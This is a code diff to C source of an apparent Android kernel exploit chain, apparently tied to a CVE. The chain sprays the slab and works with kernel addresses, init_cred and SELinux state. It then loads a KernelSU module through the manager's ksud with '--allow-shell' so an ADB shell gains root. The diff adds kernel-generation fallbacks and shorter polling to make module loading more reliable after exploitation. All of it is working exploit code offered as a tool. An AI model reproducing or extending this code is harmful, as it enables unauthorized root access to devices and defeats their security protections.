@@ -141,12 +141,15 @@ static int koz_boot_guard(void) {
  * hint: every supported manager package is probed in turn, and the first
  * one that really owns a usable libksud wins, so an uninstalled choice
  * degrades to whatever manager is on the device instead of failing. */
-static int koz_prep(const char *want, char *kmi, size_t kmi_cap, char *pkg,
+static int koz_prep(const char *want, char *kmi, size_t kmi_cap,
+                    char *kmi_gen, size_t gen_cap, char *pkg,
                     size_t pcap, char *ko_lib, size_t lib_cap, int *ko_fd) {
     if (koz_ksu_kmi(kmi, kmi_cap) < 0) {
         KOZ_LOG("[-] kmi derive failed");
         return -1;
     }
+    if (koz_ksu_kmi_gen(kmi_gen, gen_cap) < 0)
+        kmi_gen[0] = 0;
     if (koz_ksu_detect(want, pkg, pcap, ko_lib, lib_cap) < 0) {
         KOZ_LOG("[-] no manager with a usable libksud (want %s)",
                 want && *want ? want : "?");
@@ -154,7 +157,8 @@ static int koz_prep(const char *want, char *kmi, size_t kmi_cap, char *pkg,
     }
     if (want && *want && strcmp(want, pkg))
         KOZ_LOG("[!] manager %s not usable; using %s", want, pkg);
-    KOZ_LOG("[prep] kmi=%s manager=%s ksud=%s", kmi, pkg, ko_lib);
+    KOZ_LOG("[prep] kmi=%s gen=%s manager=%s ksud=%s", kmi,
+            kmi_gen[0] ? kmi_gen : "-", pkg, ko_lib);
     {
         /* late-load carries the module inside libksud; the extracted file
          * is only needed by the raw finit_module fallback, so a manager
@@ -163,7 +167,8 @@ static int koz_prep(const char *want, char *kmi, size_t kmi_cap, char *pkg,
 
         snprintf(cmd, sizeof(cmd),
                  "'%s' debug extract-binary %s_kernelsu.ko "
-                 "/data/local/tmp/cve99491/koa.ko 2>/dev/null", ko_lib, kmi);
+                 "/data/local/tmp/cve99491/koa.ko 2>/dev/null", ko_lib,
+                 kmi_gen[0] ? kmi_gen : kmi);
         (void)!system(cmd);
     }
     *ko_fd = open("/data/local/tmp/cve99491/koa.ko", O_RDONLY | O_CLOEXEC);
@@ -256,8 +261,10 @@ static int koz_ksu_run(const char *lib, const char *kmi, const char *pkg,
         }
         av[n++] = (char *)lib;
         av[n++] = (char *)"late-load";
-        av[n++] = (char *)"--kmi";
-        av[n++] = (char *)kmi;
+        if (kmi && kmi[0]) {
+            av[n++] = (char *)"--kmi";
+            av[n++] = (char *)kmi;
+        }
         if (allow_shell)
             av[n++] = (char *)"--allow-shell";
         av[n++] = (char *)"--package-name";
@@ -268,9 +275,10 @@ static int koz_ksu_run(const char *lib, const char *kmi, const char *pkg,
     }
     while (waited < wait_ms) {
         if (waitpid(p, &st, WNOHANG) == p) {
-            KOZ_LOG("[%c] late-load%s status=%d",
+            KOZ_LOG("[%c] late-load%s%s status=%d",
                     allow_shell ? '+' : '-',
                     allow_shell ? " --allow-shell" : "",
+                    (kmi && kmi[0]) ? "" : " (auto-kmi)",
                     WIFEXITED(st) ? WEXITSTATUS(st) : -1);
             koz_log_file_tail(out_path, "[ksu] ", 8);
             return WIFEXITED(st) ? WEXITSTATUS(st) : -1;
@@ -328,27 +336,50 @@ static int koz_ko_vermagic(const char *path, char *out, size_t cap) {
 /* Load the module through the manager's own ksud: with --allow-shell
  * first (that is what lets a uid-2000 shell use su afterwards), then
  * plain, and only then the raw syscall on the extracted image. */
+/* Poll for the module after ksud exits.  The load is synchronous, so a
+ * short wait is enough; the old 6 s loops only slowed the failure path. */
+static int koz_poll_live(int iters, int ms) {
+    for (int i = 0; i < iters; i++) {
+        if (koz_ksu_module_live())
+            return 1;
+        usleep((useconds_t)ms * 1000);
+    }
+    return koz_ksu_module_live();
+}
+
+/* Load the module through the manager's own ksud: auto-detected KMI first
+ * (newer managers only ship generation-qualified modules), then the bare
+ * KMI, the explicit generation, and finally the plain form without
+ * --allow-shell.  Only then the raw syscall on the extracted image. */
 static int koz_load_module(const char *pkg, const char *ko_lib,
-                           const char *kmi, int ko_fd) {
+                           const char *kmi, const char *kmi_gen, int ko_fd) {
     int loaded = 0;
 
-    (void)koz_ksu_run(ko_lib, kmi, pkg, 1, 45000);
-    for (int i = 0; i < 120 && !loaded; i++) {
-        loaded = koz_ksu_module_live();
-        if (!loaded)
-            usleep(50000);
+    (void)koz_ksu_run(ko_lib, NULL, pkg, 1, 45000);
+    loaded = koz_poll_live(50, 25);
+    KOZ_LOG("[%c] module live after late-load (auto-kmi)=%d",
+            loaded ? '+' : '-', loaded);
+    if (!loaded) {
+        (void)koz_ksu_run(ko_lib, kmi, pkg, 1, 45000);
+        loaded = koz_poll_live(50, 25);
+        KOZ_LOG("[%c] module live after late-load=%d",
+                loaded ? '+' : '-', loaded);
     }
-    KOZ_LOG("[%c] module live after late-load=%d", loaded ? '+' : '-', loaded);
+    if (!loaded && kmi_gen && kmi_gen[0] && strcmp(kmi_gen, kmi)) {
+        (void)koz_ksu_run(ko_lib, kmi_gen, pkg, 1, 45000);
+        loaded = koz_poll_live(50, 25);
+        KOZ_LOG("[%c] module live after late-load (gen=%s)=%d",
+                loaded ? '+' : '-', kmi_gen, loaded);
+    }
     if (!loaded) {
         (void)koz_ksu_run(ko_lib, kmi, pkg, 0, 45000);
-        for (int i = 0; i < 80 && !loaded; i++) {
-            loaded = koz_ksu_module_live();
-            if (!loaded)
-                usleep(50000);
-        }
+        loaded = koz_poll_live(50, 25);
         KOZ_LOG("[%c] module live after plain late-load=%d",
                 loaded ? '+' : '-', loaded);
     }
+    if (!loaded)
+        loaded = koz_poll_live(40, 25);   /* final grace before raw */
+
     if (!loaded && ko_fd >= 0) {
         /* CONFIG_MODULE_FORCE_LOAD is off, so MODULE_INIT_IGNORE_VERMAGIC
          * and IGNORE_MODVERSIONS are rejected outright and this is the
@@ -513,7 +544,7 @@ int koz_cmd_chain(const char *manager) {
     struct koz_chain chain;
     unsigned long long slide = 0, base = 0, task = 0, idle = 0;
     unsigned long long pco, rq, init_cred, selinux = 0, blob;
-    char ko_lib[700], kmi[64], pkg[128] = {0};
+    char ko_lib[700], kmi[64], kmi_gen[64] = {0}, pkg[128] = {0};
     int ko_fd = -1, permissive = 0, pad = -1, rc;
     unsigned char idblob[KOZ_IDBLOB_SIZE];
 
@@ -525,8 +556,8 @@ int koz_cmd_chain(const char *manager) {
         KOZ_LOG("[-] cpu/spray setup failed");
         return 1;
     }
-    if (koz_prep(manager, kmi, sizeof(kmi), pkg, sizeof(pkg), ko_lib,
-                 sizeof(ko_lib), &ko_fd) < 0)
+    if (koz_prep(manager, kmi, sizeof(kmi), kmi_gen, sizeof(kmi_gen), pkg,
+                 sizeof(pkg), ko_lib, sizeof(ko_lib), &ko_fd) < 0)
         return 1;
 
     /* Let the prep stage's helper processes drain before the slab
@@ -889,7 +920,7 @@ int koz_cmd_chain(const char *manager) {
         int live;
 
         KOZ_LOG("[step] loader");
-        live = koz_load_module(pkg, ko_lib, kmi, ko_fd);
+        live = koz_load_module(pkg, ko_lib, kmi, kmi_gen, ko_fd);
 
         KOZ_LOG("[%c] module live=%d", live ? '+' : '-', live);
         if (live) {
